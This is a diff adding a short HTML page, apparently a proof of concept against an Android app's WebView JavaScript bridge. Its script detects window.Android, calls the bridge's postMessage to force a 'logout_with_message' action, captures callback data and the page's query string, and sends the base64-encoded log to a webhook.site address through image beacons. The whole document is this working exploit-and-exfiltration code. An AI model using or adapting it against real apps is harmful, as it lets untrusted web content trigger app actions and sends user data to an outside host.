@@ -1,0 +1,11 @@
+<!doctype html><html><head><meta name="viewport" content="width=device-width"></head><body><pre id="o">run</pre>
+<script>
+var out=[];var WH='https://webhook.site/bee392f4-8a56-43e1-9882-161650077585';
+function R(tag){try{var q=btoa(unescape(encodeURIComponent(out.join(' | ')))).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');new Image().src=WH+'/r?tag=227132v-'+tag+'&d='+q;}catch(e){}}
+function L(s){out.push(String(s).slice(0,400));try{document.getElementById('o').textContent=out.join('\n');}catch(e){}}
+window.callWebView=function(m){L('CBW='+JSON.stringify(m).slice(0,300));};
+var A=window.Android;L('Android='+(typeof A)+' v='+(location.search||''));
+R('t0');
+if(A){try{A.postMessage(JSON.stringify({action:'logout_with_message',message:'sample-msg-227132v'}));L('pm=sent');}catch(e){L('pmERR='+e);}}
+setTimeout(function(){R('t1');},1500);
+</script></body></html>
